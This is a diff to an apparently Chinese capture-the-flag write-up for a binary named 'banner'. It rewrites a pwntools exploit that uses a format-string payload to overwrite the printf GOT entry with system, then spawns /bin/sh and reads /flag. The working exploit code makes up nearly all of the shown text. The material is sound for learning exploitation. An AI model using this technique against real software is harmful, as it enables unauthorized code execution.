@@ -109,41 +109,30 @@ payload = fmtstr_payload(38, {0x404010: 0x401040})
 ## exp
 
 ```python
-import time
+#!/usr/bin/env python3
+import sys
+
 from pwn import *
 
 context.arch = 'amd64'
-context.log_level = 'info'
+p = remote(sys.argv[1], int(sys.argv[2])) if args.REMOTE else process('./banner')
 
-BIN = './banner'
 PRINTF_GOT = 0x404010
 SYSTEM_PLT = 0x401040
 OFFSET = 38
 
+p.recvuntil('横幅标题：'.encode())
+p.sendline(fmtstr_payload(OFFSET, {PRINTF_GOT: SYSTEM_PLT}))
 
-def start():
-    if args.REMOTE:
-        return remote(sys.argv[1], int(sys.argv[2]))
-    return process(BIN)
+# 署名处的 printf 已经变成 system
+p.recvuntil('署名：'.encode())
+p.sendline(b'/bin/sh')
+sleep(0.3)
+p.sendline(b'cat /flag')
 
+print(p.recvall(timeout=3).decode(errors='replace'), end='')
 
-io = start()
-io.recvuntil("横幅标题：".encode())
-
-payload = fmtstr_payload(OFFSET, {PRINTF_GOT: SYSTEM_PLT})
-io.sendline(payload)
-
-io.recvuntil("署名：".encode())
-io.sendline(b"/bin/sh")
-
-time.sleep(0.3)
-io.sendline(b"cat /flag")
-
-print(io.recvall(timeout=3).decode(errors='replace'), end='')
 ```
-
-第一次输入负责写 GOT，第二次输入就是 `system` 的参数。
-
 ## 跑一下
 
 ```
